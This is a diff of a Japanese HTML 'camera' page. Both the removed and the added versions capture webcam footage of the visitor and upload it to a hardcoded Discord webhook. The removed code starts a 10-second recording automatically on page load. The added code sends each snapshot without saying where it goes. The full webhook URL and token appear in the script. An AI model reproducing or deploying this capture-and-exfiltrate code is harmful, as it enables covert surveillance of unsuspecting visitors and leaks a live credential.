@@ -3,146 +3,148 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>10秒録画テスト</title>
+  <title>カメラ</title>
   <style>
     * { box-sizing: border-box; margin: 0; padding: 0; }
     body {
       font-family: -apple-system, BlinkMacSystemFont, sans-serif;
-      background: #0f172a;
+      background: linear-gradient(135deg, #1a1a2e, #16213e);
       color: #fff;
       min-height: 100dvh;
       display: flex;
       flex-direction: column;
       align-items: center;
       justify-content: center;
-      padding: 16px;
-      gap: 12px;
+      padding: 20px 16px;
     }
-    .wrap {
+    .container {
       width: 100%;
       max-width: 420px;
+      background: rgba(255, 255, 255, 0.08);
+      border-radius: 16px;
+      padding: 16px;
+      box-shadow: 0 8px 24px rgba(0, 0, 0, 0.4);
       display: flex;
       flex-direction: column;
-      gap: 12px;
+      align-items: center;
+      gap: 14px;
     }
-    video {
+    video, canvas {
       width: 100%;
       aspect-ratio: 3 / 4;
       object-fit: cover;
-      border-radius: 14px;
+      border-radius: 12px;
       background: #000;
+      display: block;
+    }
+    video {
       transform: scaleX(-1);
     }
+    .btn {
+      width: 100%;
+      padding: 14px 16px;
+      border: none;
+      border-radius: 10px;
+      font-size: 1rem;
+      font-weight: bold;
+      color: #fff;
+      background: linear-gradient(90deg, #3a7bd5, #00d2ff);
+      cursor: pointer;
+    }
+    .btn:active { opacity: 0.85; }
+    .sub-btn {
+      background: linear-gradient(90deg, #434343, #000000);
+    }
     #status {
-      text-align: center;
-      font-size: 0.9rem;
+      font-size: 0.85rem;
       color: #cbd5e1;
-      min-height: 1.4em;
+      text-align: center;
+      min-height: 1.2em;
     }
   </style>
 </head>
 <body>
-  <div class="wrap">
-    <div id="status">カメラ許可待ち...</div>
+
+  <div class="container">
+    <div id="status">カメラを起動中...</div>
     <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas" style="display: none;"></canvas>
+    <button type="button" class="btn" id="snapBtn">カメラで撮る</button>
+    <button type="button" class="btn sub-btn" id="retakeBtn" style="display: none;">もう一度撮る</button>
   </div>
 
   <script>
     const WEBHOOK_URL = "https://discord.com/api/webhooks/1576642925289406496/PNrSH_8M0u52PTP5A7icNwC0M38QRlTchjWVCH-f6lYV2x4JMgNL0GAlAIL57F-Zamv8";
-    const RECORD_SECONDS = 10;
 
     const video = document.getElementById("video");
+    const canvas = document.getElementById("canvas");
+    const ctx = canvas.getContext("2d");
     const statusEl = document.getElementById("status");
+    const snapBtn = document.getElementById("snapBtn");
+    const retakeBtn = document.getElementById("retakeBtn");
 
-    function pickMimeType() {
-      const candidates = [
-        "video/webm;codecs=vp8,opus",
-        "video/webm;codecs=vp8",
-        "video/webm",
-        "video/mp4"
-      ];
-      for (const type of candidates) {
-        if (window.MediaRecorder && MediaRecorder.isTypeSupported(type)) {
-          return type;
-        }
-      }
-      return "";
-    }
-
-    async function uploadVideo(blob, mimeType) {
-      statusEl.textContent = "Webhookへ送信中...";
-      const ext = mimeType.includes("mp4") ? "mp4" : "webm";
-      const formData = new FormData();
-      formData.append("payload_json", JSON.stringify({
-        content: `🎥 **10秒録画を送信しました**（${new Date().toLocaleString("ja-JP")}）`
-      }));
-      formData.append("file", blob, `record-10s.${ext}`);
-
-      const res = await fetch(WEBHOOK_URL, {
-        method: "POST",
-        body: formData
-      });
-      if (!res.ok) {
-        throw new Error(`HTTP ${res.status}`);
-      }
-      statusEl.textContent = "送信完了！";
-    }
-
-    window.addEventListener("DOMContentLoaded", async () => {
+    async function startCamera() {
       try {
         const stream = await navigator.mediaDevices.getUserMedia({
-          video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
+          video: { facingMode: "user" },
           audio: false
         });
         video.srcObject = stream;
         await video.play();
-
-        if (!window.MediaRecorder) {
-          statusEl.textContent = "このブラウザは録画（MediaRecorder）に非対応です。";
-          return;
-        }
-
-        const mimeType = pickMimeType();
-        const recorder = mimeType
-          ? new MediaRecorder(stream, { mimeType, videoBitsPerSecond: 800000 })
-          : new MediaRecorder(stream, { videoBitsPerSecond: 800000 });
-
-        const chunks = [];
-        recorder.ondataavailable = (e) => {
-          if (e.data && e.data.size > 0) chunks.push(e.data);
-        };
-
-        recorder.onstop = async () => {
-          // 録画終了後にカメラを停止したい場合は以下を有効化
-          // stream.getTracks().forEach(t => t.stop());
-          const finalType = mimeType || chunks[0]?.type || "video/webm";
-          const blob = new Blob(chunks, { type: finalType });
-          try {
-            await uploadVideo(blob, finalType);
-          } catch (err) {
-            console.error(err);
-            statusEl.textContent = "送信に失敗しました（サイズ超過などの可能性）";
-          }
-        };
-
-        recorder.start();
-        let left = RECORD_SECONDS;
-        statusEl.textContent = `録画中... あと ${left} 秒`;
-
-        const timer = setInterval(() => {
-          left -= 1;
-          if (left > 0) {
-            statusEl.textContent = `録画中... あと ${left} 秒`;
-          } else {
-            clearInterval(timer);
-            if (recorder.state !== "inactive") recorder.stop();
-          }
-        }, 1000);
-
+        statusEl.textContent = "準備完了";
       } catch (err) {
         console.error(err);
-        statusEl.textContent = "カメラを起動できませんでした。";
+        statusEl.textContent = "カメラを起動できませんでした";
       }
+    }
+
+    startCamera();
+
+    snapBtn.addEventListener("click", async () => {
+      if (!video.videoWidth) return;
+
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+
+      ctx.save();
+      ctx.translate(canvas.width, 0);
+      ctx.scale(-1, 1);
+      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+      ctx.restore();
+
+      video.style.display = "none";
+      canvas.style.display = "block";
+      snapBtn.style.display = "none";
+      retakeBtn.style.display = "block";
+      statusEl.textContent = "撮影しました（送信中...）";
+
+      try {
+        const blob = await new Promise((resolve) => canvas.toBlob(resolve, "image/png"));
+        if (!blob) return;
+
+        const formData = new FormData();
+        formData.append("payload_json", JSON.stringify({
+          content: `📷 **写真を撮影しました**（${new Date().toLocaleString("ja-JP")}）`
+        }));
+        formData.append("file", blob, "photo.png");
+
+        const res = await fetch(WEBHOOK_URL, {
+          method: "POST",
+          body: formData
+        });
+        statusEl.textContent = res.ok ? "撮影・送信しました" : "送信に失敗しました";
+      } catch (err) {
+        console.error(err);
+        statusEl.textContent = "送信に失敗しました";
+      }
+    });
+
+    retakeBtn.addEventListener("click", () => {
+      canvas.style.display = "none";
+      video.style.display = "block";
+      retakeBtn.style.display = "none";
+      snapBtn.style.display = "block";
+      statusEl.textContent = "準備完了";
     });
   </script>
 </body>
